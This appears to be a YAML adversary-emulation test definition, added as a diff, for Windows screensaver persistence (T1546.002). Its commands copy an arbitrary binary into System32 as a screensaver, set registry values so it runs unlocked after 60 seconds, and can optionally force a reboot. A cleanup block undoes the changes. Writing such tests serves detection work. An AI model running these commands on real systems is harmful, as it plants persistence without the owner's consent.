@@ -1,0 +1,44 @@
+technique_id: T1546.002
+name: 'Event Triggered Execution: Screensaver'
+platform: windows
+tests:
+- name: Set Arbitrary Binary as Screensaver
+  description: This test copies a binary into the Windows System32 folder and sets
+    it as the screensaver so it will execute for persistence. Requires a reboot and
+    logon.
+  command: 'reg export "HKEY_CURRENT_USER\Control Panel\Desktop" %userprofile%\backup.reg
+
+    copy #{input_binary} "%SystemRoot%\System32\evilscreensaver.scr"
+
+    reg.exe add "HKEY_CURRENT_USER\Control Panel\Desktop" /v ScreenSaveActive /t REG_SZ
+    /d 1 /f
+
+    reg.exe add "HKEY_CURRENT_USER\Control Panel\Desktop" /v ScreenSaveTimeout /t
+    REG_SZ /d 60 /f
+
+    reg.exe add "HKEY_CURRENT_USER\Control Panel\Desktop" /v ScreenSaverIsSecure /t
+    REG_SZ /d 0 /f
+
+    reg.exe add "HKEY_CURRENT_USER\Control Panel\Desktop" /v SCRNSAVE.EXE /t REG_SZ
+    /d "%SystemRoot%\System32\evilscreensaver.scr" /f
+
+    if #{reboot} NEQ 0 shutdown /r /t 0
+
+    '
+  cleanup: 'reg import %userprofile%\backup.reg
+
+    del %userprofile%\backup.reg
+
+    del %SystemRoot%\System32\evilscreensaver.scr
+
+    '
+  input_arguments:
+    input_binary:
+      description: Executable binary to use in place of screensaver for persistence
+      type: path
+      default: C:\Windows\System32\cmd.exe
+    reboot:
+      description: Set to non-zero value if you want the test to reboot the system
+        so that changes take effect
+      type: integer
+      default: '0'
